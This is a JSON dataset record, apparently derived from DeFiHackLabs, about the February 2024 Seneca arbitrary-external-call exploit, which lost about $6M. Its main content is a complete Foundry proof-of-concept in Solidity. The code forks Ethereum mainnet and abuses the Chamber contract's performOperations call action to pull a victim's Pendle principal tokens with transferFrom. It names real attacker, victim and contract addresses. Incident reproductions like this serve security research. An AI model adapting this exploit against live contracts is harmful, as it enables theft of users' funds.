@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240228_seneca",
+  "slug": "seneca_arbitraryextern",
+  "vuln_type": "Arbitrary External Call Vulnerability",
+  "protocol_name": "Seneca",
+  "attack_date": "2024-02-28",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Seneca - Arbitrary External Call Vulnerability - Lost: ~6M - Lost: ~6M",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~$6M\n// Attacker : https://etherscan.io/address/0x94641c01a4937f2c8ef930580cf396142a2942dc\n// Vuln Contract : https://etherscan.io/address/0x65c210c59b43eb68112b7a4f75c8393c36491f06\n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0x23fcf9d4517f7cc39815b09b0a80c023ab2c8196c826c93b4100f2e26b701286\n\n// @Analysis\n// https://twitter.com/Phalcon_xyz/status/1763045563040411876\n\ninterface IChamber {\n    function performOperations(\n        uint8[] memory actions,\n        uint256[] memory values,\n        bytes[] memory datas\n    ) external payable returns (uint256 value1, uint256 value2);\n}\n\ncontract ContractTest is Test {\n    IChamber private constant Chamber = IChamber(0x65c210c59B43EB68112b7a4f75C8393C36491F06);\n    IERC20 private constant PendlePrincipalToken = IERC20(0xB05cABCd99cf9a73b19805edefC5f67CA5d1895E);\n    address private constant victim = 0x9CBF099ff424979439dFBa03F00B5961784c06ce;\n    uint8 public constant OPERATION_CALL = 30;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 19_325_936);\n        vm.label(address(Chamber), \"Chamber\");\n        vm.label(address(PendlePrincipalToken), \"PendlePrincipalToken\");\n        vm.label(victim, \"victim\");\n    }\n\n    function testExploit() public {\n        // Datas\n        uint256 amount = PendlePrincipalToken.balanceOf(victim);\n        bytes memory callData =\n            abi.encodeWithSignature(\"transferFrom(address,address,uint256)\", victim, address(this), amount);\n        bytes memory data = abi.encode(address(PendlePrincipalToken), callData, uint256(0), uint256(0), uint256(0));\n        bytes[] memory datas = new bytes[](1);\n        datas[0] = data;\n\n        // Actions\n        uint8[] memory actions = new uint8[](1);\n        actions[0] = OPERATION_CALL;\n\n        // Values\n        uint256[] memory values = new uint256[](1);\n        values[0] = uint256(0);\n\n        emit log_named_decimal_uint(\n            \"Exploiter PendlePrincipalToken balance before attack\",\n            PendlePrincipalToken.balanceOf(address(this)),\n            PendlePrincipalToken.decimals()\n        );\n\n        Chamber.performOperations(actions, values, datas);\n\n        emit log_named_decimal_uint(\n            \"Exploiter PendlePrincipalToken balance after attack\",\n            PendlePrincipalToken.balanceOf(address(this)),\n            PendlePrincipalToken.decimals()\n        );\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-02/Seneca_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~6M"
+  }
+}
